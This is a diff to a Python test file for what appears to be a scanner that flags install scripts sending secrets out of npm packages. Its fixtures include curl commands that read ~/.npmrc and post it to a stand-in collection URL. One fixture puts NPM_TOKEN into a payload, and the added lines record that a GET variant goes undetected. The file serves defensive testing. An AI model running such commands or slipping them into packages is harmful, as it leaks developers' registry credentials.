@@ -52,6 +52,8 @@ def test_secret_send_requires_install_reachability_source_payload_and_external_p
     old = package("sample", "1.0.0", "echo ready")
     direct = package("sample", "1.0.1", 'curl --data-binary "$(cat ~/.npmrc)" https://example.com/collect')
     assert findings(old, direct)["R_secret_send"].status == "hit"
+    direct_get = package("sample", "1.0.1", 'curl -X GET -d "$(cat ~/.npmrc)" https://example.com/collect')
+    assert findings(old, direct_get)["R_secret_send"].status == "no_hit"
     new = package("sample", "1.0.1", "node install.js")
     new["install.js"] = (
         b"const payload = {token: process.env.NPM_TOKEN};\n"
